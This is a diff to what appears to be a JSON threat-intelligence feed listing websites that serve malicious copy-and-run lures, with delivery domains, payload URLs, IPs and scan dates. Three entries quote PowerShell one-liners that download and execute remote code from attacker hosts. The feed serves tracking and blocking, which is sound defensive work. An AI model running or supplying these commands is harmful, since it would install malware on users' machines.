@@ -1,5 +1,57 @@
 [
   {
+    "UrlDomain": "mypixelstocks.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "172.67.183.194"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxo990w816da0omlsk2u0oun",
+    "ScannedAt": "2026-12-15T05:22:32.869000+00:00"
+  },
+  {
+    "UrlDomain": "myprofessionalentrepreneur.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxo990qj16d90omll6fm3m4o",
+    "ScannedAt": "2026-12-15T05:22:32.330000+00:00"
+  },
+  {
     "UrlDomain": "www.labyrinthofenchantment.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -40835,27 +40887,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmwhfjvpu0squ0oml2nvcen03",
     "ScannedAt": "2026-11-15T06:04:51.287000+00:00"
-  },
-  {
-    "UrlDomain": "peaceandh.net",
-    "DeliveryUrl": [
-      "browse-cloud.codes"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "77.37.53.85"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-cloud.codes/2e1afda887033c57",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-cloud.codes/2e1afda887033c57'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-cloud.codes/2e1afda887033c57"
-    ],
-    "ReportId": "cmwhdrkmr0skk0omlnjzy4s28",
-    "ScannedAt": "2026-11-15T05:14:51.096000+00:00"
   }
 ]
